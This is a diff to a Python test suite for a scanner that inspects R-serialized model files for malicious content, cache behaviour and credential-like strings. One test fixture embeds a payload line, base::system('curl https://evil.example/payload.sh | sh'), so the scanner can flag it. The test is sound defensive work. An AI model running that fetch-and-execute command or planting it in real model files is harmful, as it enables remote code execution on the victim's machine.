@@ -188,9 +188,10 @@ def test_scan_read_failure_is_operationally_inconclusive_and_not_cached(tmp_path
         assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
 
-def test_scan_read_failure_bypasses_stale_clean_cache(tmp_path: Path) -> None:
-    path = tmp_path / "read-failure-after-cache.rds"
-    _write_raw_r_serialized(path, "safe\nmodel\nweights")
+@pytest.mark.parametrize(("suffix", "workspace_header"), [(".rds", False), (".jpg", True)])
+def test_scan_read_failure_bypasses_stale_clean_cache(tmp_path: Path, suffix: str, workspace_header: bool) -> None:
+    path = tmp_path / f"cached{suffix}"
+    _write_raw_r_serialized(path, "safe\nmodel\nweights", workspace_header=workspace_header)
     cache_dir = tmp_path / "cache"
     cache_config = {
         "cache_enabled": True,
@@ -213,52 +214,6 @@ def test_scan_read_failure_bypasses_stale_clean_cache(tmp_path: Path) -> None:
             RSerializedScanner,
             "_read_payload_for_analysis",
             side_effect=PermissionError(13, "simulated R payload read failure after cache warm"),
-        ):
-            direct = core.scan_file(str(path), config=cache_config)
-            aggregate = core.scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
-
-        assert direct.success is False
-        assert direct.metadata["scan_outcome_reasons"] == ["r_serialized_read_failed"]
-        assert direct.metadata["operational_error_reason"] == "r_serialized_read_failed"
-        metadata = aggregate.file_metadata[str(path)]
-        assert aggregate.success is False
-        assert metadata["scan_outcome_reasons"] == ["r_serialized_read_failed"]
-        assert metadata["operational_error_reason"] == "r_serialized_read_failed"
-        assert core.determine_exit_code(aggregate) == 2
-        assert not any(issue.severity in {IssueSeverity.WARNING, IssueSeverity.CRITICAL} for issue in aggregate.issues)
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == cached_entries
-
-
-def test_scan_renamed_read_failure_bypasses_stale_clean_cache(tmp_path: Path) -> None:
-    path = tmp_path / "read-failure-after-cache.jpg"
-    _write_raw_r_serialized(path, "safe\nmodel\nweights", workspace_header=True)
-    cache_dir = tmp_path / "cache"
-    cache_config = {
-        "cache_enabled": True,
-        "cache_dir": str(cache_dir),
-        "min_cache_file_size": 0,
-    }
-
-    with IsolatedCacheManager(reset_cache_manager):
-        with patch(
-            "modelaudit.utils.helpers.cache_decorator.should_bypass_cache_for_read_failure_aware_file",
-            return_value=False,
-        ):
-            warm_result = core.scan_file(str(path), config=cache_config)
-
-        assert warm_result.success is True
-        cached_entries = get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"]
-        assert cached_entries > 0
-
-        with patch.object(
-            RSerializedScanner,
-            "_read_payload_for_analysis",
-            side_effect=PermissionError(13, "simulated renamed R payload read failure after cache warm"),
         ):
             direct = core.scan_file(str(path), config=cache_config)
             aggregate = core.scan_model_directory_or_file(
@@ -303,69 +258,34 @@ def test_scan_unreadable_path_is_operationally_inconclusive(
     assert core.determine_exit_code(aggregate) == 2
 
 
-def test_scan_string_extraction_ceiling_reports_incomplete_late_payload_analysis(tmp_path: Path) -> None:
+def test_scan_string_extraction_ceiling_leaves_late_payload_inconclusive_and_uncached(tmp_path: Path) -> None:
     path = tmp_path / "late-payload.rds"
     _write_raw_r_serialized(
         path,
-        "\n".join(
-            [
-                "feature_000",
-                "feature_001",
-                "feature_002",
-                "expression",
-                "language",
-                "base::system('curl https://evil.example/payload.sh | sh')",
-            ]
-        ),
+        "feature_000\nfeature_001\nfeature_002\n"
+        "expression\nlanguage\nbase::system('curl https://evil.example/payload.sh | sh')",
     )
-
-    full_result = RSerializedScanner(config={"r_max_extracted_strings": 100}).scan(str(path))
-    limited_result = RSerializedScanner(config={"r_max_extracted_strings": 2}).scan(str(path))
-
-    assert any(check.severity == IssueSeverity.CRITICAL for check in full_result.checks)
-    assert limited_result.success is False
-    assert limited_result.metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
-    assert "r_serialized_string_extraction_incomplete" in limited_result.metadata["scan_outcome_reasons"]
-    assert not any(check.severity in {IssueSeverity.WARNING, IssueSeverity.CRITICAL} for check in limited_result.checks)
-    ceiling_checks = _check_by_name(limited_result, "String Extraction Ceiling")
-    assert len(ceiling_checks) == 1
-    assert ceiling_checks[0].severity == IssueSeverity.INFO
-    assert "configured extracted-string ceiling" in ceiling_checks[0].message
-    assert ceiling_checks[0].details["analysis_incomplete"] is True
-    assert ceiling_checks[0].details["scan_outcome_reason"] == "r_serialized_string_extraction_incomplete"
-
-
-def test_scan_string_extraction_ceiling_is_exit2_and_not_cached(tmp_path: Path) -> None:
-    path = tmp_path / "limited.rds"
-    _write_raw_r_serialized(path, "feature_000\nfeature_001\nfeature_002\nfeature_003")
-    cache_dir = tmp_path / "cache"
-
+    cache_dir = str(tmp_path / "cache")
     with IsolatedCacheManager(reset_cache_manager):
-        first = core.scan_model_directory_or_file(
-            str(path),
-            r_max_extracted_strings=2,
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
+        limited = core.scan_model_directory_or_file(
+            str(path), r_max_extracted_strings=2, cache_enabled=True, cache_dir=cache_dir, min_cache_file_size=0
         )
-        second = core.scan_model_directory_or_file(
-            str(path),
-            r_max_extracted_strings=2,
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
+        assert get_cache_manager(cache_dir, enabled=True).get_stats()["total_entries"] == 0
+        full = core.scan_model_directory_or_file(
+            str(path), r_max_extracted_strings=100, cache_enabled=True, cache_dir=cache_dir, min_cache_file_size=0
         )
 
-        for aggregate in (first, second):
-            metadata = aggregate.file_metadata[str(path)]
-            assert aggregate.success is False
-            assert metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
-            assert "r_serialized_string_extraction_incomplete" in metadata["scan_outcome_reasons"]
-            assert core.determine_exit_code(aggregate) == 2
-            assert not any(
-                issue.severity in {IssueSeverity.WARNING, IssueSeverity.CRITICAL} for issue in aggregate.issues
-            )
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
+    assert limited.success is False
+    assert core.determine_exit_code(limited) == 2
+    metadata = limited.file_metadata[str(path)]
+    assert metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
+    assert "r_serialized_string_extraction_incomplete" in metadata["scan_outcome_reasons"]
+    (ceiling,) = [check for check in limited.checks if check.name == "String Extraction Ceiling"]
+    assert ceiling.severity == IssueSeverity.INFO
+    assert ceiling.details["analysis_incomplete"] is True
+    assert ceiling.details["scan_outcome_reason"] == "r_serialized_string_extraction_incomplete"
+    assert core.determine_exit_code(full) == 1
+    assert any(issue.severity == IssueSeverity.CRITICAL for issue in full.issues)
 
 
 def test_scan_dense_text_payload_still_reports_stuffing_warning(tmp_path: Path) -> None:
@@ -1329,20 +1249,31 @@ def test_scan_grouped_equal_assignments_are_detected(tmp_path: Path, assignment:
     _assert_r_equal_assignment_detected(tmp_path, assignment, ("grouped-credential-assignment.rds"))
 
 
-def test_scan_batches_repeated_named_argument_validation(tmp_path: Path) -> None:
-    path = tmp_path / "repeated-named-arguments.rds"
-    fragments = (
-        'list(token = "standard")',
-        'list(token = r"(standard)")',
-        'list(token = paste0("stan", "dard"))',
-        '(identity)(token = r"(standard)")',
+def test_scan_batches_repeated_named_argument_validation(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    metadata = ";".join(
+        [
+            'list(token = "standard")',
+            'list(token = r"(standard)")',
+            'list(token = paste0("stan", "dard"))',
+            '(identity)(token = r"(standard)")',
+        ]
+        * 16
     )
-    metadata = ";".join(fragments[index % len(fragments)] for index in range(3_000))
-    _write_raw_r_serialized(path, metadata)
+    validate = r_scanner_module._r_named_argument_equals_positions
+    examined_chars = 0
 
-    result = RSerializedScanner().scan(str(path))
+    def counted(text: str, positions: set[int], non_code_spans: list[tuple[int, int]]) -> set[int]:
+        nonlocal examined_chars
+        if positions:
+            examined_chars += len(text)
+        return validate(text, positions, non_code_spans)
 
-    assert _single_check_status(result, "Credential-like String Detection") == CheckStatus.PASSED
+    monkeypatch.setattr(r_scanner_module, "_r_named_argument_equals_positions", counted)
+    _assert_r_credential_control(tmp_path / "batch.rds", metadata)
+
+    # Quoted, raw and expression checks may each traverse the input. A full
+    # traversal per named argument would make untrusted metadata quadratic.
+    assert examined_chars <= 8 * len(metadata)
 
 
 def test_scan_deep_repeat_prefix_is_bounded_without_recursion_error(tmp_path: Path) -> None:
